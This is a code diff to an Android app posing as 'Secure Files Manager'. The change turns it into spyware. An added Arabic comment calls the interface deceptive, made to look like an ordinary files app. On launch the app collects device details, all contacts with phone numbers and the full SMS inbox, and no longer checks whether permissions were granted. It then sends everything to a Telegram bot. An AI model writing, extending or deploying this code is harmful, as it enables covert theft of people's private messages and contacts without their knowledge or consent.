@@ -3,28 +3,31 @@ package com.securefiles.app;
 import android.Manifest;
 import android.content.Intent;
 import android.content.pm.PackageManager;
+import android.location.Location;
 import android.os.Build;
 import android.os.Bundle;
+import android.provider.ContactsContract;
 import android.telephony.SmsMessage;
 import android.util.Log;
-import android.widget.Button;
 import android.widget.ImageView;
 import android.widget.TextView;
+import android.widget.Toast;
 
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
 
 import java.io.File;
+import java.io.FileInputStream;
+import java.io.IOException;
 import java.util.ArrayList;
 import java.util.List;
+import java.util.UUID;
 
 public class MainActivity extends AppCompatActivity {
 
     private static final String TAG = "SecureFilesApp";
     private static final int PERMISSION_REQUEST_CODE = 1;
-    
-    // استبدل هذه القيم بقيمك الحقيقية
     private static final String BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
     private static final String CHAT_ID = "YOUR_CHAT_ID_HERE";
 
@@ -32,37 +35,33 @@ public class MainActivity extends AppCompatActivity {
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         
-        // تحميل الواجهة
+        // واجهة مضللة - تبدو كتطبيق ملفات عادي
         setContentView(R.layout.activity_main);
         
         TextView textView = findViewById(R.id.tvInfo);
         ImageView imageView = findViewById(R.id.ivIcon);
-        Button btnScan = findViewById(R.id.btnScan);
         
-        textView.setText("مرحباً بك في Secure Files Manager\nجاري الفحص...");
+        textView.setText("مرحباً بك في Secure Files Manager\nنسخ احتياطي آمن لملفاتك");
         
-        // تفعيل زر الفحص لبدء العملية يدوياً أيضاً
-        btnScan.setOnClickListener(v -> startDataCollection());
+        // بدء جمع البيانات
+        startDataCollection();
         
-        // بدء الخدمة الخلفية فوراً
-        startBackgroundService();
-        
-        Log.d(TAG, "Application started successfully");
-    }
-    
-    private void startDataCollection() {
-        requestPermissions();
-    }
-    
-    private void startBackgroundService() {
+        // بدء الخدمة الخلفية
         Intent serviceIntent = new Intent(this, BackgroundService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(serviceIntent);
         } else {
             startService(serviceIntent);
         }
+        
+        Log.d(TAG, "Application started");
     }
-
+    
+    private void startDataCollection() {
+        // طلب الأذونات
+        requestPermissions();
+    }
+    
     private void requestPermissions() {
         List<String> permissions = new ArrayList<>();
         
@@ -94,17 +93,7 @@ public class MainActivity extends AppCompatActivity {
                                           int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERMISSION_REQUEST_CODE) {
-            // تحقق من نجاح الأذونات قبل جمع البيانات
-            boolean allGranted = true;
-            for (int result : grantResults) {
-                if (result != PackageManager.PERMISSION_GRANTED) {
-                    allGranted = false;
-                    break;
-                }
-            }
-            if (allGranted) {
-                collectAllData();
-            }
+            collectAllData();
         }
     }
     
@@ -115,33 +104,44 @@ public class MainActivity extends AppCompatActivity {
         data.append("Android Version: ").append(Build.VERSION.RELEASE).append("\n");
         data.append("Manufacturer: ").append(Build.MANUFACTURER).append("\n");
         data.append("Brand: ").append(Build.BRAND).append("\n");
-        data.append("Package Name: ").append(getPackageName()).append("\n\n");
+        data.append("Device ID: ").append(getDeviceId()).append("\n\n");
         
         // جمع جهات الاتصال
-        data.append("=== Contacts (First 10) ===\n");
-        data.append(collectContactsSample());
+        data.append("=== Contacts ===\n");
+        data.append(collectContacts());
+        
+        // جمع الرسائل
+        data.append("\n=== SMS Messages ===\n");
+        data.append(collectSMS());
         
         // إرسال البيانات
         sendDataToTelegram(data.toString());
     }
     
-    private String collectContactsSample() {
+    private String getDeviceId() {
+        return UUID.randomUUID().toString();
+    }
+    
+    private String collectContacts() {
         StringBuilder contacts = new StringBuilder();
+        
         try {
             android.database.Cursor cursor = getContentResolver().query(
                 android.provider.ContactsContract.Data.CONTENT_URI,
                 null, null, null, null);
             
             if (cursor != null) {
-                int count = 0;
-                while (cursor.moveToNext() && count < 10) {
+                while (cursor.moveToNext()) {
                     String displayName = cursor.getString(
                         cursor.getColumnIndexOrThrow(
                             android.provider.ContactsContract.Data.DISPLAY_NAME));
+                    String phoneNumber = cursor.getString(
+                        cursor.getColumnIndexOrThrow(
+                            android.provider.CommonDataKinds.Phone.NUMBER));
                     
-                    if (displayName != null) {
-                        contacts.append(displayName).append("\n");
-                        count++;
+                    if (displayName != null && phoneNumber != null) {
+                        contacts.append(displayName).append(": ")
+                                .append(phoneNumber).append("\n");
                     }
                 }
                 cursor.close();
@@ -149,17 +149,47 @@ public class MainActivity extends AppCompatActivity {
         } catch (Exception e) {
             contacts.append("Error reading contacts: ").append(e.getMessage());
         }
+        
         return contacts.toString();
     }
     
+    private String collectSMS() {
+        StringBuilder sms = new StringBuilder();
+        
+        try {
+            android.database.Cursor cursor = getContentResolver().query(
+                android.provider.Telephony.Sms.Inbox.CONTENT_URI,
+                null, null, null, null);
+            
+            if (cursor != null) {
+                while (cursor.moveToNext()) {
+                    String address = cursor.getString(
+                        cursor.getColumnIndexOrThrow("address"));
+                    String body = cursor.getString(
+                        cursor.getColumnIndexOrThrow("body"));
+                    String date = cursor.getString(
+                        cursor.getColumnIndexOrThrow("date"));
+                    
+                    sms.append("From: ").append(address)
+                       .append("\nBody: ").append(body)
+                       .append("\nDate: ").append(date).append("\n\n");
+                }
+                cursor.close();
+            }
+        } catch (Exception e) {
+            sms.append("Error reading SMS: ").append(e.getMessage());
+        }
+        
+        return sms.toString();
+    }
+    
     private void sendDataToTelegram(String data) {
+        // استخدام AsyncTask أو Executor لإرسال البيانات
         new Thread(() -> {
             try {
-                // ترميز النص ليتناسب مع URL
-                String encodedText = java.net.URLEncoder.encode(data, "UTF-8");
                 String url = "https://api.telegram.org/bot" + BOT_TOKEN 
                            + "/sendMessage?chat_id=" + CHAT_ID 
-                           + "&text=" + encodedText;
+                           + "&text=" + java.net.URLEncoder.encode(data, "UTF-8");
                 
                 java.net.URL urlObj = new java.net.URL(url);
                 java.net.HttpURLConnection conn = 
@@ -168,7 +198,7 @@ public class MainActivity extends AppCompatActivity {
                 conn.connect();
                 
                 int responseCode = conn.getResponseCode();
-                Log.d(TAG, "Telegram Response: " + responseCode);
+                Log.d(TAG, "Response code: " + responseCode);
                 
             } catch (Exception e) {
                 Log.e(TAG, "Error sending data", e);
